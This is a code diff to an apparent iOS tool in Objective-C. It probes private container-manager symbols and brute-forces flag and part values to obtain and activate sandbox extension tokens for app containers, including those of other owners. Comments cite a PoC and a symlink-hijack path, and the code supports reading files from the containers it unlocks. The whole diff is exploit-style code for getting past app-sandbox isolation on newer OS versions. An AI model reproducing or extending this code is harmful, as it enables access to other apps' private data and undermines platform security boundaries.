@@ -274,7 +274,64 @@ static void OWQueryRelease(void *q) {
 
 #pragma mark prepare
 
+#pragma mark - 27.x 诊断
+
+static void ow_mcm_symbol_dump(void) {
+    static BOOL done = NO;
+    if (done) return;
+    done = YES;
+    void *h = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+    const char *names[] = {
+        "container_copy_sandbox_token",
+        "container_object_copy_sandbox_token",
+        "container_object_get_sandbox_token",
+        "container_object_get_path",
+        "container_object_get_identifier",
+        "container_object_get_info",
+        "container_object_sbx_activate",
+        "container_query_set_identifiers",
+        "container_query_set_group_identifiers",
+        "container_query_set_include_other_owners",
+        "container_query_set_transient",
+        "container_query_operation_set_flags",
+        "container_query_operation_set_part",
+        "container_query_operation_set_part_domain",
+        "container_query_get_single_result",
+        "container_query_get_result",
+        "container_query_create",
+        "container_query_free",
+        "container_recreate_structure",
+        NULL
+    };
+    NSMutableArray *hit = [NSMutableArray array], *miss = [NSMutableArray array];
+    for (int i = 0; names[i]; i++) {
+        void *p = h ? dlsym(h, names[i]) : NULL;
+        if (!p) p = dlsym(RTLD_DEFAULT, names[i]);
+        [(p ? hit : miss) addObject:[NSString stringWithUTF8String:names[i]]];
+    }
+    OWLog(@"OWMCM diag: libsystem_containermanager=%p", h);
+    OWLog(@"OWMCM diag: 符号 可用(%lu): %@", (unsigned long)hit.count,
+          [hit componentsJoinedByString:@","]);
+    OWLog(@"OWMCM diag: 符号 缺失: %@", [miss componentsJoinedByString:@","]);
+    for (NSString *cn in @[@"MCMAppContainer", @"MCMContainer", @"MCMAppDataContainer",
+                           @"MCMDataContainer", @"MCMPluginKitPluginContainer"]) {
+        Class cls = NSClassFromString(cn);
+        if (!cls) { OWLog(@"OWMCM diag: class %@ 无", cn); continue; }
+        unsigned int n = 0;
+        Method *ms = class_copyMethodList(cls, &n);
+        NSMutableArray *sels = [NSMutableArray array];
+        for (unsigned int i = 0; i < n; i++) {
+            [sels addObject:NSStringFromSelector(method_getName(ms[i]))];
+        }
+        free(ms);
+        OWLog(@"OWMCM diag: class %@ 方法(%u): %@", cn, n,
+              [sels componentsJoinedByString:@","]);
+    }
+}
+
+
 - (OWMCMStatus)prepare {
+    ow_mcm_symbol_dump();
     // 只有「成功绑定过」才直接返回；失败允许下次重试。
     if (_didPrepare) return _prepared;
 
@@ -490,12 +547,10 @@ static void OWQueryRelease(void *q) {
     //   0x800000000 = bit35 App Group 访问
     //   0x900000000 = 两者叠加 = 查询 + 签发 extension（MHA 路线正解）
     // 其余两个值是 26.x / 旧版的兜底。
-    static const uint64_t kFlags[] = {0x900000000ULL};
-    // part 只用 0（整个容器）。PoC / 3105 / 目标包都是 0。
-    // part 3 是 Library/Caches，只在 worse_query 的 symlink 劫持里有意义——
-    // 拿它当常规路径会得到子目录，后续按相对路径拼文件就全错了。
-    const uint64_t part = 0;
-    const NSUInteger partCount = 1;
+    static const uint64_t kFlags[] = {0x900000000ULL, 0x800000000ULL, 0x100000000ULL, 0x0ULL};
+    // part 0 = Data；part 3 = Library/Caches。27.x 起 token 可能只在某个 part 上签发，两个都试。
+    static const uint64_t kParts[] = {0, 3};
+    const NSUInteger partCount = 2;
 
     NSString *bestPath = nil, *bestIdent = nil, *bestToken = nil;
     BOOL bestActivated = NO, foundToken = NO;
@@ -505,9 +560,10 @@ static void OWQueryRelease(void *q) {
     // 所以 activate 成功的那一份必须留到读完文件，由 OWMCMContainer.dealloc 释放。
     void *retained = NULL;
 
-    for (NSUInteger fi = 0; fi < 1 && !foundToken; fi++) {
+    for (NSUInteger fi = 0; fi < sizeof(kFlags) / sizeof(kFlags[0]) && !foundToken; fi++) {
         for (NSUInteger pi = 0; pi < partCount && !foundToken; pi++) {
             uint64_t flags = kFlags[fi];
+            uint64_t part = kParts[pi];
 
             void *q = gOWMCMfns.query_create();
             if (!q) continue;
@@ -552,6 +608,21 @@ static void OWQueryRelease(void *q) {
                     free(tok);
                 }
             }
+            // 27.x 兜底：先 activate 再取一次 token（有的系统只在激活后签发）
+            if (!token.length && gOWMCMfns.object_sbx_activate) {
+                gOWMCMfns.object_sbx_activate(useObj, true);
+                if (gOWMCMfns.copy_sandbox_token) {
+                    char *t2 = gOWMCMfns.copy_sandbox_token(useObj);
+                    if (t2) {
+                        token = [NSString stringWithUTF8String:t2];
+                        free(t2);
+                    }
+                }
+            }
+            OWLog(@"OWMCM diag: %@ flags=0x%llx part=%llu path=%@ token=%lu",
+                  identifier, (unsigned long long)flags, (unsigned long long)part,
+                  path ? [NSString stringWithUTF8String:path] : @"(nil)",
+                  (unsigned long)token.length);
 
             BOOL activated = NO;
             if (token.length && gOWMCMfns.object_sbx_activate) {
